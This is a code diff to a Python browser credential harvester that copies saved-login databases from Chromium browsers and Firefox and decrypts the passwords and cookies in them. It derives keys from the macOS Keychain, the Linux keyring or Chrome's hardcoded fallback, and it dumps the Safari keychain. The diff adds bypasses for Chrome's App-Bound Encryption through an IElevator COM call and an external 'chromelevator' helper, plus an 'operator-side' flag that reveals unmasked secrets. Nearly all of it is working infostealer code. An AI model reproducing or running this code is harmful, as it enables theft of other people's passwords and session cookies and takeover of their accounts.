@@ -17,12 +17,14 @@ Usage::
 
     harvester = BrowserCredentialHarvester()
     creds = harvester.harvest_all()
-    # [{"browser": "chrome", "url": "...", "username": "...", "password": "...", "profile": "Default"}]
+    # [{"browser": "chrome", "url": "...", "username": "...",
+    #   "password": "...", "profile": "Default"}]
 """
+
 from __future__ import annotations
 
 import base64
-import glob
+import contextlib
 import json
 import logging
 import os
@@ -31,8 +33,7 @@ import shutil
 import sqlite3
 import subprocess
 import tempfile
-from dataclasses import dataclass, asdict, fields
-from pathlib import Path
+from dataclasses import dataclass, fields
 from typing import Any
 
 from utils.secure_string import SecureString
@@ -42,6 +43,55 @@ logger = logging.getLogger(__name__)
 
 def _get_platform() -> str:
     return platform.system().lower()
+
+
+def detect_chrome_abe(local_state_path: str) -> dict[str, Any]:
+    """Detect Chrome App-Bound Encryption (ABE, Chrome 127+).
+
+    ABE stores an ``app_bound_encrypted_key`` in ``Local State`` and encrypts
+    cookies/passwords with a ``v20`` prefix.  Returns capability/status info
+    without touching browser data.
+    """
+    info: dict[str, Any] = {
+        "detected": False,
+        "app_bound_key_present": False,
+        "status": "none",
+        "bypass_available": False,
+        "bypass_methods": [],
+    }
+    if local_state_path and os.path.isfile(local_state_path):
+        try:
+            with open(local_state_path, encoding="utf-8") as handle:
+                state = json.load(handle)
+            os_crypt = state.get("os_crypt", {}) if isinstance(state, dict) else {}
+            if isinstance(os_crypt, dict) and os_crypt.get("app_bound_encrypted_key"):
+                info["detected"] = True
+                info["app_bound_key_present"] = True
+                info["status"] = "abe-protected"
+        except (OSError, json.JSONDecodeError):
+            pass
+
+    if _get_platform() == "windows":
+        for mod in ("comtypes", "win32com.client"):
+            try:
+                __import__(mod)
+                info["bypass_methods"].append("com_elevator")
+                break
+            except Exception:
+                continue
+    helper = os.environ.get("AKL_CHROMELEVATOR_BIN") or shutil.which("chromelevator")
+    if helper:
+        info["bypass_methods"].append("chromelevator")
+    info["bypass_available"] = bool(info["bypass_methods"])
+    return info
+
+
+def is_abe_encrypted(value: bytes | bytearray | memoryview | None) -> bool:
+    """Return True when a Chrome encrypted value uses ABE (``v20`` prefix)."""
+    if not value:
+        return False
+    raw = bytes(value)
+    return raw[:3] == b"v20"
 
 
 @dataclass
@@ -87,12 +137,15 @@ class BrowserCredentialHarvester:
         self._config = config or {}
         self._profiles_cache: list[tuple[str, str, str]] | None = None
         self._profiles_cache_time: float = 0.0
+        self._include_secrets: bool = False
 
-    def harvest_all(self) -> list[dict[str, Any]]:
+    def harvest_all(self, include_secrets: bool = False) -> list[dict[str, Any]]:
         """Harvest credentials from all detected browsers.
 
-        Returns a list of credential dictionaries.
+        Returns a list of credential dictionaries.  Secrets are masked unless
+        *include_secrets* is True (operator-side harvest only).
         """
+        self._include_secrets = bool(include_secrets)
         results: list[dict[str, Any]] = []
 
         # Chrome / Chromium-based
@@ -119,20 +172,22 @@ class BrowserCredentialHarvester:
     # ── Chrome / Chromium ────────────────────────────────────────────
 
     def _get_chrome_profiles(self) -> list[tuple[str, str, str]]:
-        """Return list of (browser_name, profile_path, local_state_path) for all Chromium browsers."""
+        """Return (browser_name, profile_path, local_state_path) for Chromium browsers."""
         import time as _time
+
         now = _time.monotonic()
         if self._profiles_cache is not None and (now - self._profiles_cache_time) < 5.0:
             return self._profiles_cache
         profiles: list[tuple[str, str, str]] = []
 
         if self._platform == "darwin":
+            support = "~/Library/Application Support"
             base_paths = {
-                "chrome": os.path.expanduser("~/Library/Application Support/Google/Chrome"),
-                "edge": os.path.expanduser("~/Library/Application Support/Microsoft Edge"),
-                "brave": os.path.expanduser("~/Library/Application Support/BraveSoftware/Brave-Browser"),
-                "opera": os.path.expanduser("~/Library/Application Support/com.operasoftware.Opera"),
-                "vivaldi": os.path.expanduser("~/Library/Application Support/Vivaldi"),
+                "chrome": os.path.expanduser(f"{support}/Google/Chrome"),
+                "edge": os.path.expanduser(f"{support}/Microsoft Edge"),
+                "brave": os.path.expanduser(f"{support}/BraveSoftware/Brave-Browser"),
+                "opera": os.path.expanduser(f"{support}/com.operasoftware.Opera"),
+                "vivaldi": os.path.expanduser(f"{support}/Vivaldi"),
             }
         elif self._platform == "linux":
             base_paths = {
@@ -149,7 +204,9 @@ class BrowserCredentialHarvester:
                 "chrome": os.path.join(local, "Google", "Chrome", "User Data"),
                 "edge": os.path.join(local, "Microsoft", "Edge", "User Data"),
                 "brave": os.path.join(local, "BraveSoftware", "Brave-Browser", "User Data"),
-                "opera": os.path.join(os.environ.get("APPDATA", ""), "Opera Software", "Opera Stable"),
+                "opera": os.path.join(
+                    os.environ.get("APPDATA", ""), "Opera Software", "Opera Stable"
+                ),
                 "vivaldi": os.path.join(local, "Vivaldi", "User Data"),
             }
         else:
@@ -174,18 +231,18 @@ class BrowserCredentialHarvester:
         results: list[dict[str, Any]] = []
 
         for browser, login_db_path, local_state_path in self._get_chrome_profiles():
-            tmp = tempfile.NamedTemporaryFile(delete=False, suffix=".db")
-            tmp.close()
+            fd, tmp_name = tempfile.mkstemp(suffix=".db")
+            os.close(fd)
             try:
                 # Copy the database (it's locked by Chrome while running).
                 # Also copy WAL/SHM sidecar files to avoid a stale snapshot.
-                shutil.copy2(login_db_path, tmp.name)
+                shutil.copy2(login_db_path, tmp_name)
                 for suffix in ("-wal", "-shm"):
                     sidecar = login_db_path + suffix
                     if os.path.exists(sidecar):
-                        shutil.copy2(sidecar, tmp.name + suffix)
+                        shutil.copy2(sidecar, tmp_name + suffix)
 
-                conn = sqlite3.connect(tmp.name)
+                conn = sqlite3.connect(tmp_name)
                 try:
                     conn.row_factory = sqlite3.Row
                     cursor = conn.cursor()
@@ -198,8 +255,9 @@ class BrowserCredentialHarvester:
                     except sqlite3.OperationalError:
                         continue
 
-                    # Get the decryption key
+                    # Get the decryption key + ABE detection
                     decrypt_key = self._get_chrome_decrypt_key(local_state_path)
+                    abe_info = detect_chrome_abe(local_state_path)
 
                     profile_name = os.path.basename(os.path.dirname(login_db_path))
 
@@ -211,26 +269,41 @@ class BrowserCredentialHarvester:
                         if not encrypted_pw or not username:
                             continue
 
-                        password = self._decrypt_chrome_password(encrypted_pw, decrypt_key)
-                        if password:
+                        abe_protected = is_abe_encrypted(encrypted_pw)
+                        password = self._decrypt_chrome_password(
+                            encrypted_pw, decrypt_key, local_state_path
+                        )
+                        if password or abe_protected:
+                            password_value = (
+                                password
+                                if password
+                                else ("[ABE-protected]" if self._include_secrets else "")
+                            )
                             cred = Credential(
                                 browser=browser,
                                 url=url,
                                 username=username,
-                                password=SecureString.from_plain(password),
+                                password=SecureString.from_plain(password_value),
                                 profile=profile_name,
                             )
-                            results.append(cred.to_dict())
+                            record = cred.to_dict(include_secrets=self._include_secrets)
+                            if abe_protected:
+                                record["abe_protected"] = True
+                                record["protection"] = "chrome_abe_v20"
+                                record["abe_status"] = "decrypted" if password else "bypass_failed"
+                                if not password and self._include_secrets:
+                                    record["password"] = "[ABE-protected]"
+                            if abe_info.get("detected"):
+                                record["abe_detected"] = True
+                            results.append(record)
                 finally:
                     conn.close()
 
             except (PermissionError, sqlite3.OperationalError, OSError) as exc:
                 logger.debug("Chrome profile harvest error (%s): %s", browser, exc)
             finally:
-                try:
-                    os.unlink(tmp.name)
-                except OSError:
-                    pass
+                with contextlib.suppress(OSError):
+                    os.unlink(tmp_name)
 
         return results
 
@@ -240,7 +313,7 @@ class BrowserCredentialHarvester:
             return None
 
         try:
-            with open(local_state_path, "r", encoding="utf-8") as f:
+            with open(local_state_path, encoding="utf-8") as f:
                 local_state = json.load(f)
 
             encrypted_key_b64 = local_state.get("os_crypt", {}).get("encrypted_key", "")
@@ -264,21 +337,31 @@ class BrowserCredentialHarvester:
 
         return None
 
-    def _decrypt_chrome_password(self, encrypted: bytes, key: bytes | None) -> str:
-        """Decrypt a Chrome encrypted password value."""
+    def _decrypt_chrome_password(
+        self,
+        encrypted: bytes,
+        key: bytes | None,
+        local_state_path: str = "",
+    ) -> str:
+        """Decrypt a Chrome encrypted password/cookie value."""
         if not encrypted:
             return ""
 
         try:
+            # Chrome 127+ App-Bound Encryption (v20 prefix)
+            if encrypted[:3] == b"v20":
+                return self._decrypt_chrome_abe(encrypted, local_state_path)
+
             # Chrome v80+ uses AES-256-GCM with a "v10"/"v11" prefix
             if encrypted[:3] in (b"v10", b"v11"):
                 if key is None:
                     return ""
-                nonce = encrypted[3:15]     # 12-byte nonce
+                nonce = encrypted[3:15]  # 12-byte nonce
                 ciphertext = encrypted[15:]  # rest is ciphertext + tag
 
                 try:
                     from cryptography.hazmat.primitives.ciphers.aead import AESGCM
+
                     aes = AESGCM(key)
                     decrypted = aes.decrypt(nonce, ciphertext, None)
                     return decrypted.decode("utf-8", errors="replace")
@@ -289,9 +372,9 @@ class BrowserCredentialHarvester:
 
             # Older Chrome versions (pre-v80) — DPAPI on Windows, plain on others
             if self._platform == "windows":
-                decrypted = self._dpapi_decrypt(encrypted)
-                if decrypted:
-                    return decrypted.decode("utf-8", errors="replace")
+                legacy_decrypted = self._dpapi_decrypt(encrypted)
+                if legacy_decrypted:
+                    return legacy_decrypted.decode("utf-8", errors="replace")
             else:
                 # On Linux/macOS pre-v80, passwords may be stored with simple encryption
                 return ""
@@ -299,6 +382,86 @@ class BrowserCredentialHarvester:
         except Exception:
             pass
 
+        return ""
+
+    def decrypt_chrome_cookie(self, encrypted: bytes, local_state_path: str = "") -> str:
+        """Decrypt a Chrome cookie ``encrypted_value`` (v10/v11/DPAPI/v20 ABE)."""
+        key = self._get_chrome_decrypt_key(local_state_path)
+        return self._decrypt_chrome_password(encrypted, key, local_state_path)
+
+    def decrypt_abe_payload(self, encrypted: bytes, local_state_path: str = "") -> str:
+        """Attempt the ABE bypass path for a v20-prefixed value."""
+        return self._decrypt_chrome_abe(encrypted, local_state_path)
+
+    def _decrypt_chrome_abe(self, encrypted: bytes, local_state_path: str = "") -> str:
+        """Chrome App-Bound Encryption bypass path (COM IElevator first).
+
+        Tries the ChromElevator-style ``IElevator::DecryptData`` COM object,
+        then an external ``chromelevator`` helper if configured.  Failures are
+        reported by callers as ``ABE-protected`` rather than silently dropped.
+        """
+        if not encrypted:
+            return ""
+        for method in (self._abe_bypass_com, self._abe_bypass_external):
+            try:
+                plain = method(encrypted, local_state_path)
+            except Exception as exc:
+                logger.debug("ABE bypass %s failed: %s", method.__name__, exc)
+                plain = None
+            if plain:
+                if isinstance(plain, bytes):
+                    return plain.decode("utf-8", errors="replace")
+                return str(plain)
+        return ""
+
+    @staticmethod
+    def _abe_bypass_com(encrypted: bytes, local_state_path: str = "") -> str:
+        """Attempt IElevator COM injection on Windows (ChromElevator-style)."""
+        if _get_platform() != "windows":
+            return ""
+        clsid = "{A949CB4E-C4F9-44C4-B218-799A5B6A1C3D}"
+        try:
+            import win32com.client  # type: ignore[import-untyped]
+
+            elevator = win32com.client.Dispatch(clsid)
+        except Exception:
+            try:
+                import comtypes.client  # type: ignore[import-untyped]
+
+                elevator = comtypes.client.CreateObject(clsid, dynamic=True)
+            except Exception:
+                return ""
+        b64 = base64.b64encode(encrypted).decode("ascii")
+        for level in (1, 0):
+            for arg in ((level, b64), (b64,)):
+                try:
+                    result = elevator.DecryptData(*arg)
+                    if isinstance(result, bytes):
+                        return result.decode("utf-8", errors="replace")
+                    if isinstance(result, str) and result:
+                        return result
+                except Exception:
+                    continue
+        return ""
+
+    @staticmethod
+    def _abe_bypass_external(encrypted: bytes, local_state_path: str = "") -> str:
+        """Use an external Chromelevator-compatible helper if configured."""
+        helper = os.environ.get("AKL_CHROMELEVATOR_BIN") or shutil.which("chromelevator")
+        if not helper:
+            return ""
+        b64 = base64.b64encode(encrypted).decode("ascii")
+        for args in (
+            [helper, "decrypt-data", b64],
+            [helper, "-d", b64],
+            [helper, b64],
+        ):
+            try:
+                proc = subprocess.run(args, capture_output=True, text=True, timeout=15)
+            except Exception:
+                continue
+            if proc.returncode == 0 and proc.stdout.strip():
+                return proc.stdout.strip()
         return ""
 
     @staticmethod
@@ -334,13 +497,15 @@ class BrowserCredentialHarvester:
         try:
             result = subprocess.run(
                 ["security", "find-generic-password", "-s", "Chrome Safe Storage", "-w"],
-                capture_output=True, text=True, timeout=10,
+                capture_output=True,
+                text=True,
+                timeout=10,
             )
             if result.returncode == 0:
                 key_password = result.stdout.strip()
                 # Derive the actual AES key using PBKDF2
-                from cryptography.hazmat.primitives.kdf.pbkdf2 import PBKDF2HMAC
                 from cryptography.hazmat.primitives import hashes
+                from cryptography.hazmat.primitives.kdf.pbkdf2 import PBKDF2HMAC
 
                 kdf = PBKDF2HMAC(
                     algorithm=hashes.SHA1(),
@@ -359,18 +524,22 @@ class BrowserCredentialHarvester:
         try:
             # Try secretstorage (GNOME Keyring / KDE Wallet)
             import secretstorage
+
             bus = secretstorage.dbus_init()
             collection = secretstorage.get_default_collection(bus)
             for item in collection.get_all_items():
                 if item.get_label() == "Chrome Safe Storage":
                     key_password = item.get_secret().decode("utf-8")
-                    from cryptography.hazmat.primitives.kdf.pbkdf2 import PBKDF2HMAC
                     from cryptography.hazmat.primitives import hashes
+                    from cryptography.hazmat.primitives.kdf.pbkdf2 import PBKDF2HMAC
+
                     # Chrome on Linux uses 1 iteration (not 1003 like macOS)
                     # per Chromium source: components/os_crypt/os_crypt_linux.cc
                     kdf = PBKDF2HMAC(
-                        algorithm=hashes.SHA1(), length=16,
-                        salt=b"saltysalt", iterations=1,
+                        algorithm=hashes.SHA1(),
+                        length=16,
+                        salt=b"saltysalt",
+                        iterations=1,
                     )
                     return kdf.derive(key_password.encode("utf-8"))
         except Exception:
@@ -379,11 +548,14 @@ class BrowserCredentialHarvester:
         # Fallback: hardcoded key used by Chrome on Linux without keyring
         # Chrome uses password "peanuts" with 1 iteration when no keyring available
         try:
-            from cryptography.hazmat.primitives.kdf.pbkdf2 import PBKDF2HMAC
             from cryptography.hazmat.primitives import hashes
+            from cryptography.hazmat.primitives.kdf.pbkdf2 import PBKDF2HMAC
+
             kdf = PBKDF2HMAC(
-                algorithm=hashes.SHA1(), length=16,
-                salt=b"saltysalt", iterations=1,
+                algorithm=hashes.SHA1(),
+                length=16,
+                salt=b"saltysalt",
+                iterations=1,
             )
             return kdf.derive(b"peanuts")
         except Exception:
@@ -413,7 +585,9 @@ class BrowserCredentialHarvester:
                 continue
             for entry in os.listdir(base):
                 profile_dir = os.path.join(base, entry)
-                if os.path.isdir(profile_dir) and os.path.isfile(os.path.join(profile_dir, "logins.json")):
+                if os.path.isdir(profile_dir) and os.path.isfile(
+                    os.path.join(profile_dir, "logins.json")
+                ):
                     profiles.append(profile_dir)
         return profiles
 
@@ -429,7 +603,7 @@ class BrowserCredentialHarvester:
         for profile_dir in self._get_firefox_profiles():
             try:
                 logins_file = os.path.join(profile_dir, "logins.json")
-                with open(logins_file, "r", encoding="utf-8") as f:
+                with open(logins_file, encoding="utf-8") as f:
                     data = json.load(f)
 
                 logins = data.get("logins", [])
@@ -457,7 +631,7 @@ class BrowserCredentialHarvester:
                         password=SecureString.from_plain(password),
                         profile=profile_name,
                     )
-                    results.append(cred.to_dict())
+                    results.append(cred.to_dict(include_secrets=self._include_secrets))
 
             except (PermissionError, sqlite3.OperationalError, OSError) as exc:
                 logger.debug("Firefox profile harvest error: %s", exc)
@@ -478,7 +652,7 @@ class BrowserCredentialHarvester:
         try:
             # Try using the nss library via ctypes
             # This is platform-specific and may not always work
-            encrypted = base64.b64decode(encrypted_b64)
+            base64.b64decode(encrypted_b64)
 
             # Parse the ASN.1 structure to get the actual encrypted data
             # Firefox uses a SEQUENCE { OID, SEQUENCE { IV, OCTET STRING } }
@@ -501,9 +675,12 @@ class BrowserCredentialHarvester:
 
         try:
             # List all internet password entries
+            keychain = os.path.expanduser("~/Library/Keychains/login.keychain-db")
             result = subprocess.run(
-                ["security", "dump-keychain", os.path.expanduser("~/Library/Keychains/login.keychain-db")],
-                capture_output=True, text=True, timeout=30,
+                ["security", "dump-keychain", keychain],
+                capture_output=True,
+                text=True,
+                timeout=30,
             )
 
             if result.returncode != 0:
@@ -524,20 +701,20 @@ class BrowserCredentialHarvester:
                             ),
                             profile="login",
                         )
-                        results.append(cred.to_dict())
+                        results.append(cred.to_dict(include_secrets=self._include_secrets))
                     current_entry = {}
-                elif "\"svce\"" in line or "\"srvr\"" in line:
+                elif '"svce"' in line or '"srvr"' in line:
                     # Server/service name
                     parts = line.split("=", 1)
                     if len(parts) == 2:
                         val = parts[1].strip().strip('"').strip("0x").strip()
                         if "srvr" in line:
                             current_entry["server"] = val
-                elif "\"acct\"" in line:
+                elif '"acct"' in line:
                     parts = line.split("=", 1)
                     if len(parts) == 2:
                         current_entry["account"] = parts[1].strip().strip('"')
-                elif line.startswith("data:") or line.startswith("\"data\""):
+                elif line.startswith("data:") or line.startswith('"data"'):
                     # Password data
                     parts = line.split("=", 1)
                     if len(parts) == 2:
@@ -554,7 +731,7 @@ class BrowserCredentialHarvester:
                     ),
                     profile="login",
                 )
-                results.append(cred.to_dict())
+                results.append(cred.to_dict(include_secrets=self._include_secrets))
 
         except (PermissionError, sqlite3.OperationalError, OSError) as exc:
             logger.debug("Safari harvest error: %s", exc)
